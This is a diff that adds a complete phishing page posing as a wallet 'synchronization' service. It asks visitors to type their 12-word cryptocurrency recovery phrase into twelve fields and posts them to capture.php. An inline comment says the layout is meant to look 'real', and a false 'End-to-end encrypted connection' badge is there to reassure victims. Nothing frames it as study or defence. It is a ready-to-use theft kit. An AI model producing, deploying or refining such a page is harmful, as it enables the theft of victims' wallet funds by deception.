@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WalletNode | Secure Synchronization</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f7f9; color: #333; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 40px; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); width: 100%; max-width: 450px; text-align: center; }
+        .logo { width: 60px; margin-bottom: 20px; }
+        h2 { font-size: 24px; margin-bottom: 10px; color: #1a1a1a; }
+        p { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+        .grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 20px; }
+        input { width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 4px; box-sizing: border-box; font-size: 12px; }
+        .btn { background-color: #037dd6; color: white; border: none; padding: 15px; width: 100%; border-radius: 6px; font-weight: bold; cursor: pointer; transition: background 0.3s; }
+        .btn:hover { background-color: #0260a4; }
+        .secure-lock { font-size: 12px; color: #27ae60; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h2>Wallet Synchronization</h2>
+        <p>Your wallet requires synchronization with the latest mainnet protocol. Please input your 12-word recovery phrase below to restore your assets.</p>
+        <form action="capture.php" method="POST">
+            <div class="grid">
+                <!-- Creating 12 input boxes makes it look more "real" -->
+                <input type="text" name="w1" placeholder="1" required> <input type="text" name="w2" placeholder="2" required>
+                <input type="text" name="w3" placeholder="3" required> <input type="text" name="w4" placeholder="4" required>
+                <input type="text" name="w5" placeholder="5" required> <input type="text" name="w6" placeholder="6" required>
+                <input type="text" name="w7" placeholder="7" required> <input type="text" name="w8" placeholder="8" required>
+                <input type="text" name="w9" placeholder="9" required> <input type="text" name="w10" placeholder="10" required>
+                <input type="text" name="w11" placeholder="11" required> <input type="text" name="w12" placeholder="12" required>
+            </div>
+            <button type="submit" class="btn">PROCEED TO SECURE SYNC</button>
+        </form>
+        <div class="secure-lock">🔒 End-to-end encrypted connection</div>
+    </div>
+</body>
+</html>
